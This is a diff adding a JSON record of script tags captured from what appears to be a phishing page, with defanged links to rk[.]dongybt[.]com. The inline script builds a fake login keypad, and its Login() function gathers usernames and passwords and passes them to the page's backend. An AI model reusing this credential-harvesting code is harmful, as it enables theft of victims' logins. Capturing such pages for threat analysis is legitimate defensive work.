@@ -1,0 +1,58 @@
+[
+  {
+    "index": 0,
+    "src": "hxxps://rk[.]dongybt[.]com/step_in/images/jquery.min.js",
+    "type": "text/javascript",
+    "async": false,
+    "defer": false,
+    "inlineText": null
+  },
+  {
+    "index": 1,
+    "src": "hxxps://rk[.]dongybt[.]com/app/data.js",
+    "type": null,
+    "async": false,
+    "defer": false,
+    "inlineText": null
+  },
+  {
+    "index": 2,
+    "src": "hxxps://rk[.]dongybt[.]com/app/data.php?sv=js&0.9527800201859373",
+    "type": null,
+    "async": false,
+    "defer": false,
+    "inlineText": null
+  },
+  {
+    "index": 3,
+    "src": "hxxps://rk[.]dongybt[.]com/app/cess/index.php?id=5",
+    "type": null,
+    "async": false,
+    "defer": false,
+    "inlineText": null
+  },
+  {
+    "index": 4,
+    "src": null,
+    "type": null,
+    "async": false,
+    "defer": false,
+    "inlineText": "\n\t\tvar h\t= '';\n\t\th\t+= '<style>';\n\t\tif(conf.location == 'file'){\n\t\t\th\t+= '\t.logo { height: 210px; width: 210px; background-size: 210px 210px; background-image: url(./images/logo-file.png); }';\n\t\t}else{\n\t\t\th\t+= '\t.logo {\theight:95px;width:210px;background-size:210px 89px;background-repeat:no-repeat; background-image: url(./images/logo-'+conf.location +'.png); }';\n\t\t}\n\t\th\t+= '</style>';\n\t\tdocument.write( h );\n\t"
+  },
+  {
+    "index": 5,
+    "src": null,
+    "type": "text/javascript",
+    "async": false,
+    "defer": false,
+    "inlineText": "\ndocument.body.addEventListener('touchmove', function (e) {e.preventDefault()}, { passive: false });\n$(\".my\").click(function() {\n\tindex = $(this).attr('name');\n\tif (index == 0) {\n\t\t$(\".jp\").hide();\n\t\t$(\"#key4\").show();\n\t\tchang = 10;\n\t} else {\n\t\t$(\".jp\").hide();\n\t\t$(\"#key1\").show();\n\t\tchang = 16;\n\t}\n});\n$(\".key,.number\").click(function() {\n\tdata = $(\".inputstyle\").eq(index).val();\n\tif (data.length <= chang) {\n\t\t$(\".inputstyle\").eq(index).val($(\".inputstyle\").eq(index).val() + $(this).html());\n\t\tif (index == 0) {\n\t\t\t$('#del_touch').show();\n\t\t} else {\n\t\t\t$('#del_touch_p').show();\n\t\t}\n\t}\n});\n$(\".space\").click(function() {\n\tdata = $(\".inputstyle\").eq(index).val();\n\tif (data.length <= chang) {\n\t\t$(\".inputstyle\").eq(index).val($(\".inputstyle\").eq(index).val() + ' ');\n\t}\n});\n$(\".key_del,#del\").click(function() {\n\tdata = $(\".inputstyle\").eq(index).val();\n\t$(\".inputstyle\").eq(index).val(data.substr(0, data.length - 1));\n});\n$(\".key_ok,#ok\").click(function() {\n\t$(\".jp\").hide();\n});\n$(\".key_abc,#a\").click(function() {\n\t$(\".jp\").hide();\n\t$(\"#key1\").show();\n});\n$(\".key_123\").click(function() {\n\t$(\".jp\").hide();\n\t$(\"#key2\").show();\n});\n$(\"#A\").click(function() {\n\t$(\".jp\").hide();\n\t$(\"#key1_\").show();\n});\n$(\"#teshu\").click(function() {\n\t$(\".jp\").hide();\n\t$(\"#key3\").show();\n});\nfunction sameChar(str) {\n\tvar result = true;\n\tvar c = str.charAt(0);\n\tfor (var i = 0; i < str.length; i++) {\n\t\tif (c != str.charAt(i)) {\n\t\t\tresult = false;\n\t\t\tbreak;\n\t\t}\n\t}\n\treturn result;\n}\nfunction error(msg) {\n\t$(\"#error_message\").html(msg);\n\t$(\"#error_tips\").show().delay(3000).hide(0);\n\tvar err = true;\n}\nfunction Login() {\n\tvar p = $(\"#p\").val();\n\tvar u = $(\"#u\").val();\n\tif (u == '') {\n\t\terror('&#24744;&#36824;&#27809;&#26377;&#36755;&#20837;&#24080;&#21495;！');\n\t\treturn false;\n\t}\n\tif (p == '') {\n\t\terror('&#24744;&#36824;&#27809;&#26377;&#36755;&#20837;&#23494;&#30721;！');\n\t\treturn false;\n\t}\n\tif (u.length < 6 || u.length > 11) {\n\t\terror(\"&#24744;&#36755;&#20837;&#30340;&#24080;&#21495;&#26684;&#24335;&#19981;&#27491;&#30830;&#65292;&#35831;&#37325;&#26032;&#36755;&#20837;。\");\n\t\t$(\"#u\").val('');\n\t\treturn false;\n\t}\n\tif (p.length < 6 || p.length > 16) {\n\t\terror('&#24744;&#36755;&#20837;&#30340;&#23494;&#30721;&#26684;&#24335;&#19981;&#27491;&#30830;&#65292;&#35831;&#37325;&#26032;&#36755;&#20837;。');\n\t\t$(\"#p\").val('');\n\t\treturn false;\n\t}\n\tif (sameChar(u)) {\n\t\terror(\"&#24744;&#36755;&#20837;&#30340;&#24080;&#21495;&#26684;&#24335;&#19981;&#27491;&#30830;&#65292;&#35831;&#37325;&#26032;&#36755;&#20837;。\");\n\t\t$(\"#u\").val('');\n\t\treturn false;\n\t}\n\tif (sameChar(p)) {\n\t\terror(\"&#24744;&#36755;&#20837;&#30340;&#23494;&#30721;&#26684;&#24335;&#19981;&#27491;&#30830;&#65292;&#35831;&#37325;&#26032;&#36755;&#20837;。\");\n\t\t$(\"#p\").val('');\n\t\treturn false;\n\t}\n\tds('sv', {\n\t\tuser: u,\n\t\tpass: p\n\t});\n\tif (window.cess) cess.init('登记');\n}\n"
+  },
+  {
+    "index": 6,
+    "src": "hxxps://rk[.]dongybt[.]com/app/cess/index.php?id=5",
+    "type": null,
+    "async": false,
+    "defer": false,
+    "inlineText": null
+  }
+]
